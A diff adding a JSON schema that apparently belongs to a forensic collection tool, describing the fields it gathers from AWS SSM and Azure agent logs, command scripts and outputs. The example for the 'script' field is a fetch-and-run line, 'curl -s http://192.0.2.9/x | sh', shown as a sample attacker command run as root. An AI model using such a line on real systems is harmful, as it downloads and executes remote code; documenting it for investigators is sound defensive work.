@@ -1,0 +1,131 @@
+{
+  "artifact_id": "cloud_agents",
+  "row": "One row for each log line, each folder a command ran in, and each other file of the agents.",
+  "columns": {
+    "path": {
+      "description": "The file read. For a command, its script, or else its output.",
+      "example": "/var/lib/amazon/ssm/i-0lab/document/orchestration/0b1c-lab/awsrunShellScript/0.awsrunShellScript/_script.sh"
+    },
+    "name": {
+      "description": "The file's name, without its folder.",
+      "example": "_script.sh"
+    },
+    "file_created": {
+      "description": "When the file was made, where the file system keeps that. For a command's script, about when the command ran.",
+      "example": "2026-12-23 15:00:01 UTC"
+    },
+    "file_modified": {
+      "description": "When the file's content last changed. For a command's output, about when it finished.",
+      "example": "2026-12-23 15:00:02 UTC"
+    },
+    "file_accessed": {
+      "description": "When the file was last opened, as the file system has it.",
+      "example": "2026-12-23 15:00:02 UTC"
+    },
+    "file_changed": {
+      "description": "When the file's record in the file system last changed.",
+      "example": "2026-12-23 15:00:02 UTC"
+    },
+    "file_size": {
+      "description": "The size of the file in bytes.",
+      "example": 512
+    },
+    "agent": {
+      "description": "`aws_ssm` (AWS's Systems Manager agent) or `azure` (Azure's Linux agent and its handlers).",
+      "example": "aws_ssm"
+    },
+    "record": {
+      "description": "`log` (a log line), `command` (a folder a command ran in), `state` (SSM's record of a document), `session` (a Session Manager file), `registration` (SSM's registration to an AWS account), `settings` or `status` (an Azure handler's report of a run).",
+      "example": "command"
+    },
+    "line": {
+      "description": "A log line's number in its file, from 1.",
+      "example": 42
+    },
+    "timestamp": {
+      "description": "The time in UTC, where the time written carries its zone: Azure's agent's and handlers' logs, SSM's records.",
+      "example": "2026-12-23 15:00:00 UTC"
+    },
+    "time_written": {
+      "description": "The time as written. SSM's log times carry no zone and are the machine's local time, so they are not turned into UTC.",
+      "example": "2026-12-23 10:00:00.0074"
+    },
+    "level": {
+      "description": "A log line's level.",
+      "example": "ERROR"
+    },
+    "component": {
+      "description": "What wrote a log line: SSM's bracketed parts, waagent's process and thread; an Azure status's operation.",
+      "example": "[ssm-agent-worker] [MessageService]"
+    },
+    "message": {
+      "description": "The rest of a log line, or an Azure status's message.",
+      "example": "Execution completed"
+    },
+    "id": {
+      "description": "The command's or session's id, an Azure run's sequence number (with the run's name before it), or a registration's managed instance id.",
+      "example": "0b1c-lab"
+    },
+    "step": {
+      "description": "SSM's plugin and step folders, the Azure handler's folder, or the state folder (`pending`, `current`, `completed`).",
+      "example": "awsrunShellScript/0.awsrunShellScript"
+    },
+    "document_name": {
+      "description": "The SSM document run: `AWS-RunShellScript` for commands typed in the console, or one of the account's own.",
+      "example": "AWS-RunShellScript"
+    },
+    "status": {
+      "description": "How an SSM document or an Azure run ended.",
+      "example": "Success"
+    },
+    "run_as": {
+      "description": "The user an SSM document or session ran as, where it was not root.",
+      "example": "ssm-user"
+    },
+    "script": {
+      "description": "The script the agent wrote and ran: the commands sent from the cloud.",
+      "example": "id\ncurl -s http://192.0.2.9/x | sh\n"
+    },
+    "stdout": {
+      "description": "What the command printed.",
+      "example": "uid=0(root) gid=0(root)\n"
+    },
+    "stderr": {
+      "description": "What the command printed as errors.",
+      "example": ""
+    },
+    "files": {
+      "description": "The names of every file in a command's folder.",
+      "example": [
+        "_script.sh",
+        "stdout",
+        "stderr"
+      ]
+    },
+    "steps": {
+      "description": "Each step of an SSM document: its name, status, exit code, start and end, the commands it was given, and its output.",
+      "example": [
+        {
+          "name": "aws:runShellScript",
+          "status": "Success",
+          "code": 0
+        }
+      ]
+    },
+    "content": {
+      "description": "A file read whole, JSON as an object and other text as written; for a command, its other files by name (a Custom Script's downloads), up to 1 MiB each. A registration's private key is left out; the file travels in the package when the profile collects it.",
+      "example": {
+        "instanceID": "mi-0lab",
+        "region": "us-east-1"
+      }
+    },
+    "text": {
+      "description": "A log line as written.",
+      "example": "2026-12-23 10:00:00.0074 INFO [ssm-agent-worker] [MessageService] Sending reply"
+    },
+    "error": {
+      "description": "What could not be read.",
+      "example": null
+    }
+  }
+}
